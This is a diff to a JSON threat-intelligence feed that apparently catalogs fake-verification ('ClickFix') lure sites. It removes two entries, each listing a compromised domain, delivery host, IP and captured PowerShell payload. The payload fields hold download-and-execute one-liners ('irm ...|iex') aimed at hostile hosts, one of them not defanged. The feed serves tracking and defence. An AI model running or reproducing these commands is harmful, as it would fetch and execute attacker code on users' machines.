@@ -8995,46 +8995,5 @@
     ],
     "ReportId": "cmx0xpoqb033i0oml8sjwv5va",
     "ScannedAt": "2026-11-28T21:40:52.729000+00:00"
-  },
-  {
-    "UrlDomain": "eltires.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "77.37.83.231"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/cbbfa66ec0158d5a",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/cbbfa66ec0158d5a'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/cbbfa66ec0158d5a"
-    ],
-    "ReportId": "cmx0wzxt202wq0omlwscpelms",
-    "ScannedAt": "2026-11-28T21:20:51.477000+00:00"
-  },
-  {
-    "UrlDomain": "kaffka.com.br",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/d1b4f0eade2f727b"
-    ],
-    "IP": [
-      "209.126.8.159"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/d1b4f0eade2f727b')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/d1b4f0eade2f727b"
-    ],
-    "ReportId": "cmx0wrmpn02tq0omlkbl6ydul",
-    "ScannedAt": "2026-11-28T21:14:23.838000+00:00"
   }
 ]
